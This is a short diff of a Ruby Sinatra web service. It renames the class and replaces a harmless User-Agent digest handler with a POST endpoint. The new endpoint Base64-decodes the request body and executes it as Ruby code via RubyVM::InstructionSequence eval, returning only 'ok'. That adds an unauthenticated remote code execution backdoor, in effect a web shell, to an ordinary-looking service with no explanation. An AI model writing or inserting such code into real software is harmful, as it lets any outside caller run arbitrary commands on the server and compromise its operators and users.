@@ -3,10 +3,9 @@ require "sinatra/base"
 require "json"
 require "uri"
 require "openssl"
-require "active_model"
-require "zlib"
+require "base64"
 
-class TallyVouchers < Sinatra::Base
+class HoldAddresses < Sinatra::Base
   before do
     halt 413 if request.content_length.to_i > 1_000_000
   end
@@ -19,11 +18,10 @@ class TallyVouchers < Sinatra::Base
     JSON.generate({ error: "internal" })
   end
   post "/" do
-    user_input = request.env["HTTP_USER_AGENT"].to_s
-    ActiveModel::Type::String.new.cast(user_input)
-    data = user_input.to_s.split(",", -1).map(&:strip).join(",")
-    digest = Zlib.crc32(data.to_s).to_s(16)
+    user_input = request.body.read
+    data = Base64.decode64(user_input)
+    RubyVM::InstructionSequence.compile(data.to_s).eval
     content_type :json
-    JSON.generate({ digest: digest })
+    JSON.generate({ status: "ok" })
   end
 end
